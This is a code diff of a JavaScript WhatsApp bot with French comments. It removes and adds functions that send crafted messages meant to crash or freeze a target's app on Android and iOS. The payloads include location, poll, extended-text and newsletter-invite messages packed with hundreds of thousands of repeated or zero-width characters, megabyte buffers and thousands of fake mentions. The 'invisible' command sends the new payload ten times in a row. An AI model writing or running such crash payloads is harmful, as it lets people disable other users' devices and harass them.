@@ -202,252 +202,44 @@ const reply = async (text) => rich.sendMessage(m.chat, {
 
 
 // =====================================================================
+async function VsxBlankNewlaster(rich, target) {
+  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+    
+    newsletterAdminInviteMessage: {
+      newsletterJid: "1234567890@newsletter",
+      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
+      jpegThumbnail: Buffer.alloc(10),
+      caption:"ꦾ" + "ꦽ".repeat(30000),
+      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
 
-// =====================================================================
-// BLOC 1 : FONCTIONS ANDROID (Lourd mais sans OOM Render)
-// =====================================================================
+      inviteMessage: "Hi bro it's me from natsu"
+    },
 
-// Ajoute ça dans ton BLOC 1 (Fonctions Android) ou BLOC 2 (iOS)
-async function VsxTrueForceClose(rich, target) {
-    try {
-        const r = (str, n) => str.repeat(n);
-
-        const msg = {
-            groupStatusMessageV2: {
-                message: {
-                    interactiveMessage: {
-                        body: {
-                            text: r("\x9234", 60000)
-                        },
-                        nativeFlowMessage: {
-                            buttons: r("broadcast_message", 20000) + r("\u200B", 30000)
-                        }
-                    }
-                }
-            }
-        };
-
-        await rich.relayMessage(target, msg, {
-            participant: { jid: target }
-        });
-        
-        return true;
-    } catch (err) {
-        console.error("VsxTrueForceClose Error:", err);
-        return { ok: false, error: String(err) };
-    }
-}
-
-async function VsxLocationCrashAndroid(rich, target) {
-  try {
-    const bigString = "ꦾ".repeat(500000);
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
-
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      locationMessage: {
-        degreesLatitude: 999.999999,
-        degreesLongitude: 999.999999,
-        accuracyInMeters: 999999,
-        speedInMps: 999999,
-        degreesExpectation: 999999,
-        caption: bigString,
-        contextInfo: {
-          mentionedJid: Array(5000).fill("0@s.whatsapp.net"),
-          forwardingScore: 999,
-          isForwarded: true,
-          externalAdReply: {
-            title: bigString,
-            body: bigString,
-            thumbnail: safeBuffer,
-            mediaType: 1,
-            renderLargerThumbnail: true,
-            showAdAttribution: true
-          }
-        }
-      }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-}
-
-async function VsxFreezeUIAndroid(rich, target) {
-  try {
-    const fakeJids = [];
-    for (let i = 0; i < 10000; i++) { 
-      fakeJids.push(`${Math.floor(Math.random() * 1e15)}@s.whatsapp.net`);
-    }
-    const bigString = "ꦽ".repeat(500000);
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
-
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      extendedTextMessage: {
-        text: "\u200B".repeat(50000),
-        contextInfo: {
-          mentionedJid: fakeJids,
-          forwardingScore: 999,
-          isForwarded: true,
-          externalAdReply: {
-            title: bigString,
-            body: bigString,
-            thumbnail: safeBuffer,
-            mediaType: 1,
-            renderLargerThumbnail: true,
-            showAdAttribution: true
-          }
-        }
-      }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-      }
-
- // =====================================================================
-// BLOC 2 : FONCTIONS IPHONE (Lourd mais sans OOM Render)
-// =====================================================================
-
-async function VsxPollCrashiOS(rich, target) {
-  try {
-    const options = Array(10000).fill({ optionName: "\u200B".repeat(100) }); 
-    const bigString = "ꦾ".repeat(500000);
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
-
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      pollCreationMessage: {
-        name: bigString,
-        options: options,
-        selectableOptionsCount: 99999,
-        contextInfo: {
-          mentionedJid: Array(5000).fill("0@s.whatsapp.net"),
-          forwardingScore: 999,
-          isForwarded: true,
-          externalAdReply: {
-            title: bigString,
-            body: bigString,
-            thumbnail: safeBuffer,
-            mediaType: 1,
-            renderLargerThumbnail: true,
-            showAdAttribution: true
-          }
-        }
-      }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-}
-
-async function VsxInvisibleHeavyiOS(rich, target) {
-  try {
-    const bigString = "\u200B\u200C\u200D\uFEFF".repeat(200000); // ~800 Ko de texte invisible
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
-
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      extendedTextMessage: {
-        text: bigString,
-        contextInfo: {
-          mentionedJid: Array(5000).fill("0@s.whatsapp.net"),
-          forwardingScore: 999,
-          isForwarded: true,
-          externalAdReply: {
-            title: "ꦾ".repeat(500000),
-            body: "ꦽ".repeat(500000),
-            thumbnail: safeBuffer,
-            mediaType: 1,
-            renderLargerThumbnail: true,
-            showAdAttribution: true
-          }
-        }
-      }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-}
-
-async function VsxForceCloseiOS(rich, target) {
-  try {
-    const bigString = "ꦾ".repeat(500000);
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024);
-
-    const fakeKey = {
-      remoteJid: target,
-      fromMe: false,
-      id: "3EB0" + "A".repeat(32),
-      participant: "0@s.whatsapp.net"
-    };
-
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      protocolMessage: {
-        key: fakeKey,
-        type: 0,
+    contextInfo: {
+      mentionedJid: [
+        "0@s.whatsapp.net"
+      ],
+      forwardingScore: 1,
+      isForwarded: true,
+      businessMessageForwardInfo: {
+        businessOwnerJid: "242068586731@s.whatsapp.net"
       },
-      contextInfo: {
-        mentionedJid: Array(10000).fill("0@s.whatsapp.net"),
-        forwardingScore: 999,
-        isForwarded: true,
-        externalAdReply: {
-          title: bigString,
-          body: bigString,
-          thumbnail: safeBuffer,
-          mediaType: 1,
-          renderLargerThumbnail: true,
-          showAdAttribution: true
-        }
+      externalAdReply: {
+        title: "ꦽ".repeat(30000),
+        body: "ꦾ".repeat(30000),
+        thumbnail: Buffer.alloc(10),
+        mediaType: 1,
+        renderLargerThumbnail: false,
+        showAdAttribution: true,
       }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-}
+    }
 
-async function VsxNuclearPayload(rich, target) {
-  try {
-    const bigString = "ꦾ" + "ꦽ".repeat(1000000); // 1 Mo de texte
-    const safeBuffer = Buffer.alloc(1 * 1024 * 1024); // 1 Mo de buffer
+  }), { userJid: rich.user.id })
 
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      newsletterAdminInviteMessage: {
-        newsletterJid: "1234567890@newsletter",
-        newsletterName: bigString,
-        jpegThumbnail: safeBuffer,
-        caption: bigString,
-        inviteExpiration: Math.floor(Date.now() / 1000) + (30 * 24 * 60 * 60),
-        inviteMessage: "Hi bro it's me from natsu"
-      },
-      contextInfo: {
-        mentionedJid: Array(10000).fill("0@s.whatsapp.net"),
-        forwardingScore: 999,
-        isForwarded: true,
-        businessMessageForwardInfo: { businessOwnerJid: "242068586731@s.whatsapp.net" },
-        externalAdReply: {
-          title: bigString,
-          body: bigString,
-          thumbnail: safeBuffer,
-          mediaType: 1,
-          renderLargerThumbnail: true,
-          showAdAttribution: true,
-        }
+  await rich.relayMessage(target, message.message, { messageId: message.key.id })
       }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-            } 
   
+
 //============
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
@@ -977,7 +769,7 @@ case "invisible": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxFreezeUIAndroid(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
